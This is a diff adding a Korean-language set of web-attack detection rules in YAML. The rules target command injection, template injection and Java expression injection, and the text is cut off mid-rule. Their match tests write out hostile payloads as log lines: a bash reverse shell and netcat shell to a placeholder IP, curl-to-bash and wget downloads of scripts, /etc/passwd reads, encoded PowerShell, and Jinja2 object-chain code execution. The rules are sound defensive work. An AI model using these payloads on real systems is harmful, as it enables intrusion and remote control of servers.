@@ -1,0 +1,562 @@
+# 웹 공격: 명령 주입·템플릿 주입·표현식 주입·JNDI·역직렬화
+# SelS 자체 작성 규칙 (공개된 공격 기법 설명을 바탕으로 직접 작성)
+area: web-attack
+defaults:
+  logsource: {category: webserver}
+  tags: [attack.initial_access]
+rules:
+- key: wa-cmdi-recon-command
+  title: 구분 기호 뒤에 id/whoami 를 붙이는 OS 명령 주입 탐색
+  description: 파라미터 끝에 ;id, |whoami, &&uname -a 를 붙여 서버가 운영체제 명령을 실행하는지 확인하는 시도.
+  level: high
+  tags: &id001 [attack.execution, attack.t1059]
+  detection:
+    sel: {c-uri|re: '(;|\|\|?|&&|`|\$\(|\n|\r)\s*(id|whoami|uname(\s+-[a-z]+)?|hostname|pwd|ifconfig|ipconfig(\s*/all)?|ver|systeminfo)\s*($|[;&|#`''\")]|\n)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /ping.php?host=127.0.0.1;id HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /tools?ip=198.51.100.1%7Cwhoami HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /cgi/diag?addr=1.1.1.1%26%26uname+-a HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api/user?id=5 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /search?q=whoami+%EB%AA%85%EB%A0%B9%EC%96%B4 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-cmdi-pipe-file-read
+  title: 명령 주입으로 /etc/passwd 등 파일 내용을 출력하려는 시도
+  description: 구분 기호 뒤에 cat /etc/passwd, type c:\windows\win.ini 같은 파일 출력 명령을 붙여 서버 파일을 읽으려는 시도.
+  level: high
+  tags: *id001
+  detection:
+    sel: {c-uri|re: '(;|\|\|?|&&|`|\$\(|\n|\r)\s*(cat|head|tail|more|less|nl|tac|type)\s+[^&]*(/etc/|/proc/|\.ini\b|\.conf\b|\.env\b|c:\\)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /ping.php?host=x;cat+/etc/passwd HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /diag?ip=1|type+c:\windows\win.ini HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /pets?q=cat+food HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=cat+etc+passwd+%EC%84%A4%EB%AA%85 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-cmdi-backtick
+  title: 백틱(`...`) 명령 치환을 이용한 명령 주입
+  description: '`id` 처럼 백틱으로 감싼 명령은 유닉스 셸이 먼저 실행한다. 이를 파라미터에 넣어 서버 명령 실행을 노리는 시도.'
+  level: high
+  tags: &id002 [attack.execution, attack.t1059.004]
+  detection:
+    sel: {c-uri|re: '`\s*(id|whoami|uname|cat|ls|wget|curl|sleep|ping|nslookup|dig|echo|sh|bash|nc|python3?|perl)\b[^`]{0,80}`'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /ping.php?host=%60id%60 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /dns?name=%60nslookup+x.example.com%60 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=%60code%60+formatting HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /md?text=%60hello%60 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-cmdi-dollar-paren
+  title: $( ) 명령 치환을 이용한 명령 주입
+  description: $(whoami) 처럼 $( ) 로 감싼 부분을 셸이 실행하는 점을 이용해 서버 명령을 실행하려는 시도.
+  level: high
+  tags: *id002
+  detection:
+    sel: {c-uri|re: '\$\(\s*(id|whoami|uname|cat|ls|wget|curl|sleep|ping|nslookup|dig|echo|sh|bash|nc|python3?|perl|base64|printf)\b'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /ping.php?host=$(whoami).x.example.com HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api?q=a$(sleep+5) HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /pay?price=$(100) HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=jquery+$(document) HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-cmdi-ifs-evasion
+  title: ${IFS} 공백 우회를 이용한 명령 주입
+  description: '공백을 막는 필터를 피하려고 셸 변수 $IFS 를 공백 대신 넣는 명령 주입 기법 (예: cat${IFS}/etc/passwd).'
+  level: high
+  tags: *id002
+  detection:
+    sel: {c-uri|re: '\$\{?IFS\}?|\$IFS\$\d'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /ping.php?host=;cat${IFS}/etc/passwd HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /p?x=;ls$IFS$9-la HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=ifs+variable HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-cmdi-download-tool
+  title: 명령 주입으로 curl/wget 을 실행해 외부 파일을 내려받는 시도
+  description: 파라미터에 ;wget http://... 처럼 다운로드 명령을 넣어 서버가 악성 파일(채굴기·봇)을 받게 만드는 시도.
+  level: critical
+  tags: [attack.command_and_control, attack.t1105]
+  detection:
+    sel: {c-uri|re: '(;|\|\|?|&&|`|\$\(|\n|\r)\s*(curl|wget|fetch|tftp|lwp-download|busybox\s+wget)\s+[^&]{0,80}(https?://|ftp://|\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3})'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /ping.php?host=1;wget+http://198.51.100.9/x.sh+-O+/tmp/x HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /a?b=%60curl+198.51.100.9/m%60 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=wget+http+example HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /blog/curl-tutorial HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-cmdi-pipe-to-shell
+  title: 내려받은 스크립트를 바로 셸로 넘기는 명령 주입
+  description: curl ... | sh 처럼 받은 스크립트를 곧바로 실행하는 명령을 파라미터에 넣은 시도. 서버 감염 직전 단계다.
+  level: critical
+  tags: *id002
+  detection:
+    sel: {c-uri|re: '(?i)(curl|wget)\s[^&]{0,120}\|\s*(sudo\s+)?(ba|z|da|k)?sh\b'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /x?c=;curl+-s+http://198.51.100.9/i.sh|bash HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=install+with+curl HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-cmdi-reverse-shell
+  title: 명령 주입 파라미터 안의 리버스 셸 명령
+  description: /dev/tcp/, nc -e, bash -i, mkfifo 같은 문구로 서버가 공격자에게 원격 셸을 열어 주게 하려는 시도.
+  level: critical
+  tags: *id002
+  detection:
+    sel: {c-uri|re: '(?i)(/dev/(tcp|udp)/\d|\bnc(at)?\s+(-\w+\s+)*-[a-z]*e\s|\bbash\s+-i\s*[<>&]|\bsh\s+-i\s*[<>&|]|mkfifo\s+/tmp/|socket\.socket\s*\(|\bsocat\s+(exec|tcp))'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /x?c=;bash+-i+>%26+/dev/tcp/198.51.100.9/4444+0>%261 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /x?c=|nc+-e+/bin/sh+198.51.100.9+4444 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=netcat+manual HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /api/tcp/status HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-cmdi-powershell
+  title: 파라미터 안의 PowerShell 실행 명령
+  description: 윈도우 서버를 노려 파라미터에 powershell -enc, -c, IEX 등을 넣어 명령을 실행하려는 시도.
+  level: critical
+  tags: [attack.execution, attack.t1059.001]
+  detection:
+    sel: {c-uri|re: '(?i)powershell(\.exe)?\s+(-\w+\s+)*(-(e|en|enc|encodedcommand|ec)\s+[a-z0-9+/=]{8,}|-c(ommand)?\s|-nop|-w(indowstyle)?\s+hid|iex|invoke-)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /a.aspx?c=%26powershell+-nop+-w+hidden+-c+iex(1) HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /x?c=|powershell.exe+-enc+SQBFAFgAIAAoAE4AZQB3AA== HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=powershell+tutorial HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /blog/learn-powershell-commands HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-cmdi-cmd-exe
+  title: 파라미터 안의 cmd.exe /c 명령 실행
+  description: 윈도우 명령 프롬프트(cmd.exe /c)를 파라미터에 넣어 서버에서 명령을 실행하려는 시도.
+  level: high
+  tags: [attack.execution, attack.t1059.003]
+  detection:
+    sel: {c-uri|re: '(?i)\bcmd(\.exe)?\s+/[ckr]\s'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /a.aspx?x=%26cmd.exe+/c+dir+c:\ HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /a?b=|cmd+/c+whoami HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=cmd+commands+list HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /cmd/settings HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-cmdi-blind-timing-oob
+  title: ping/sleep/nslookup 을 이용한 블라인드 명령 주입 확인
+  description: 결과가 화면에 안 나와도 ;sleep 10, |ping -c 5, nslookup 공격자도메인 으로 지연이나 외부 조회가 생기는지 보고 명령 주입을 확인하는 시도.
+  level: high
+  tags: *id001
+  detection:
+    sel: {c-uri|re: '(;|\|\|?|&&|`|\$\(|\n|\r)\s*(ping\s+(-\w+\s+)*-[cnw]\s*\d+|sleep\s+\d+|timeout\s+/t\s+\d+|nslookup\s+\S+|dig\s+\S+|host\s+\S+\.\w+)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /ping.php?host=x;sleep+10 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /ping.php?host=x|ping+-c+5+127.0.0.1 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /a?q=x%26%26nslookup+abc.example.com HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /tools/ping?host=example.com&count=4 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /shop?q=sleep+10+hours HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-cmdi-newline-separator
+  title: 줄바꿈(%0a)을 명령 구분자로 쓴 명령 주입
+  description: '%0a(줄바꿈)를 명령 구분 기호처럼 써서, 줄 단위로 명령을 실행하는 서버에서 새 명령을 끼워 넣으려는 시도.'
+  level: high
+  tags: *id001
+  detection:
+    sel: {c-uri-raw|re: '(?i)(%0a|%0d)\s*(id|whoami|uname|cat|ls|wget|curl|sleep|ping|nc|bash|sh)(\b|%20|\+)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /ping.php?host=127.0.0.1%0aid HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /ping.php?host=127.0.0.1%0Acat%20/etc/passwd HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /form?memo=line1%0Aline2 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /form?memo=hello%0Dworld HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-cmdi-windows-recon
+  title: 구분 기호 뒤 윈도우 정찰 명령(net user, dir c:\ 등) 주입
+  description: '&net user, |dir c:\, &tasklist 처럼 윈도우 정찰 명령을 파라미터에 이어 붙여 서버 정보를 알아내려는 시도.'
+  level: high
+  tags: [attack.execution, attack.t1059.003]
+  detection:
+    sel: {c-uri|re: '(?i)(&|\||;)\s*(net1?\s+(user|localgroup|group|share|view)\b|dir\s+[a-z]:\\|tasklist\b|wmic\s+\w+|certutil\s+-|reg\s+query\b|netstat\s+-)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /a.aspx?ip=1.1.1.1%26net+user HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /diag?h=x|dir+c:\inetpub HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=net+user+command HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /it/net-user-guide HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-cmdi-script-oneliner
+  title: 파라미터 안의 python/perl/php 한 줄 실행 명령
+  description: python -c, perl -e, php -r 같은 스크립트 한 줄 실행 명령을 파라미터에 넣어 서버에서 코드를 실행하려는 시도.
+  level: high
+  tags: *id001
+  detection:
+    sel: {c-uri|re: '(;|\|\|?|&&|`|\$\(|\n|\r)\s*(python[23]?(\.\d+)?\s+-c|perl\s+-e|php\s+-r|ruby\s+-e|node\s+-e|lua\s+-e)\s'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /x?c=;python3+-c+''import+os;os.system(%22id%22)'' HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /x?c=|perl+-e+''print+1'' HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=python+-c+usage HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /course/python-basics HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-ssti-curly-math-probe
+  title: '{{7*7}} 형태의 서버 템플릿 주입(SSTI) 탐색'
+  description: '{{7*7}} 을 넣고 화면에 49 가 나오는지 보는 템플릿 주입 확인 방법. Jinja2·Twig 등 템플릿 엔진이 사용자 입력을 코드로 해석하는지 떠본다.'
+  level: medium
+  tags: [attack.execution, attack.t1059, attack.t1190]
+  detection:
+    sel: {c-uri|re: '\{\{\s*\d+\s*[*+]\s*[''\"]?\d+[''\"]?\s*\}\}'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /hello?name=%7B%7B7*7%7D%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /p?t={{7*''7''}} HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /p?name=%7B%7Busername%7D%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /calc?q=7*7 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-ssti-dollar-math-probe
+  title: ${7*7} 형태의 표현식 주입 탐색
+  description: ${7*7} 을 넣어 자바 EL·FreeMarker·Thymeleaf 같은 엔진이 표현식을 계산하는지 떠보는 시도.
+  level: medium
+  tags: [attack.execution, attack.t1059, attack.t1190]
+  detection:
+    sel: {c-uri|re: '[$#*@]\{\s*\d+\s*[*+]\s*\d+\s*\}'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /hello?name=$%7B7*7%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /hello?name=%23%7B7*7%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /pay?price=$100 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /tpl?x=%24%7Bname%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-ssti-erb-probe
+  title: <%= %> 형태의 템플릿(ERB/JSP) 주입 탐색
+  description: <%= 7*7 %> 를 넣어 루비 ERB 나 JSP 스타일 템플릿이 입력값을 실행하는지 떠보는 시도.
+  level: medium
+  tags: [attack.execution, attack.t1059, attack.t1190]
+  detection:
+    sel: {c-uri|re: '<%=?\s*(\d+\s*[*+]\s*\d+|system|`|exec|eval|file\.|io\.|runtime|request|out\.print)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /hello?name=%3C%25%3D+7*7+%25%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /p?x=%3C%25%3D%20system(%22id%22)%20%25%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /p?discount=10%25 HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=erb+syntax HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-ssti-python-object-chain
+  title: __class__.__mro__ 등 파이썬 객체 탐색을 이용한 템플릿 주입
+  description: __class__, __mro__, __subclasses__, __globals__ 로 파이썬 내부 객체를 타고 올라가 os 모듈을 찾아 명령을 실행하려는 Jinja2 SSTI 공격.
+  level: critical
+  tags: [attack.execution, attack.t1059, attack.t1190]
+  detection:
+    sel: {c-uri|re: __(class|mro|subclasses|globals|builtins|base|bases|init|import)__}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /hello?name=%7B%7B''''.__class__.__mro__[1].__subclasses__()%7D%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /p?x={{cycler.__init__.__globals__.os.popen(''id'').read()}} HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs/python/class.html HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /search?q=python+init+method HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-ssti-jinja-globals
+  title: '{{config}}, {{request.application}} 등 템플릿 내부 객체 조회'
+  description: Jinja2/Flask 템플릿에서 config, request, lipsum, self 같은 내부 객체에 접근해 비밀키를 보거나 코드 실행으로 이어 가려는 시도.
+  level: high
+  tags: [attack.execution, attack.t1059, attack.t1190]
+  detection:
+    sel: {c-uri|re: '(?i)\{\{\s*(config|self|request|lipsum|cycler|joiner|namespace|url_for|get_flashed_messages|range)\s*(\.|\[|\|attr|\(\s*\)\s*\.)'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /hello?name=%7B%7Bconfig.items()%7D%7D HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /hello?name={{request.application}} HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /hello?name=%7B%7Bconfig%7D%7D+%EB%AC%B8%EC%84%9C HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=flask+config HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-ssti-java-template-exec
+  title: FreeMarker/Velocity 등 자바 템플릿으로 명령 실행 시도
+  description: 'freemarker.template.utility.Execute, ?new(), #set($x=...getClass()) 처럼 자바 템플릿 엔진 기능으로 운영체제 명령을 실행하려는 시도.'
+  level: critical
+  tags: [attack.execution, attack.t1059, attack.t1190]
+  detection:
+    sel: {c-uri|re: '(?i)(freemarker\.template\.utility\.(execute|objectconstructor|jythonruntime)|\?new\s*\(\s*\)|#set\s*\(\s*\$\w+\s*=[^)]*getclass\s*\()'}
+    condition: sel
+  tests:
+    match:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /p?t=%3C%23assign+ex=%22freemarker.template.utility.Execute%22?new()%3E HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /p?t=%23set(%24x=%24e.getClass().forName(''java.lang.Runtime'')) HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+    nomatch:
+    - {web: '203.0.113.7 - - [02/Dec/2026:10:00:00 +0900] "GET /docs?q=freemarker+template+guide HTTP/1.1" 200 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0"'}
+- key: wa-java-runtime-exec-in-param
+  title: 파라미터 안의 자바 Runtime.exec / ProcessBuilder 호출
+  description: java.lang.Runtime.getRuntime().exec(...) 나 ProcessBuilder 문구는 표현식·역직렬화 주입으로 명령을 실행하려는 흔적이다.
+  level: critical
+  tags: [attack.execution, attack.t1059, attack.t1190]
+  detection:
